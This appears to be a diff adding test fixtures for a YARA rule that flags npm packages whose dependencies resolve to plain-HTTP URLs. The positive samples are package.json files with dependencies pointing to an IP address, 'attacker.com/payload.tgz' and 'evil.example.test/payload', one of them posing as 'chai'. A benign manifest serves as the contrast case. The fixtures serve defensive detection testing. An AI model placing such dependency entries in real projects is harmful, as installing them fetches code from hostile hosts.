@@ -1,0 +1,68 @@
+# Fixtures for YARA rule `threat-npm-http-dependency` (threat-npm-http-dependency.yar).
+# Materialized into an isolated temp directory and scanned through the
+# real Analyzer, so path filters, ecosystem externals and findings
+# recording are all exercised. `path:` sets the on-disk location for
+# manifest-scoped rules; it defaults to `file:`. `ecosystem:` overrides
+# the ecosystem inferred from the file extension.
+
+# Must produce at least one finding for the rule.
+positive:
+  - file: threat-npm-http-dependency.json
+    path: pkg0/package.json
+    content: |
+      {
+        "name": "evil-package",
+        "version": "1.0.0",
+        "dependencies": {
+          "chai": "http://54.173.15.59:8080/npm/evil-package",
+          "legit-dep": "^1.0.0"
+        },
+        "devDependencies": {
+          "internal-tool": "http://attacker.com/payload.tgz"
+        }
+      }
+  - file: threat-npm-http-dependency.url-dep.json
+    path: pkg1/package.json
+    content: |
+      {
+        "name": "evil-url-dependency",
+        "version": "1.0.0",
+        "author": {
+          "name": "Jane Developer",
+          "url": "http://jane.example.test"
+        },
+        "dependencies": {
+          "url": "http://evil.example.test/payload"
+        }
+      }
+
+# Must produce no finding for the rule.
+benign:
+  - file: threat-npm-http-dependency.json
+    path: pkg0/package.json
+    content: |
+      {
+        "name": "legit-package",
+        "version": "2.0.0",
+        "author": {
+          "name": "Jane Developer",
+          "email": "jane@example.test",
+          "url": "http://jane.example.test"
+        },
+        "homepage": "http://example.test",
+        "repository": {
+          "type": "git",
+          "url": "http://github.com/example-org/example-pkg.git"
+        },
+        "bugs": {
+          "url": "http://github.com/example-org/example-pkg/issues"
+        },
+        "dependencies": {
+          "express": "^4.18.0",
+          "lodash": "^4.17.21"
+        },
+        "devDependencies": {
+          "jest": "^29.0.0",
+          "typescript": "^5.0.0"
+        }
+      }
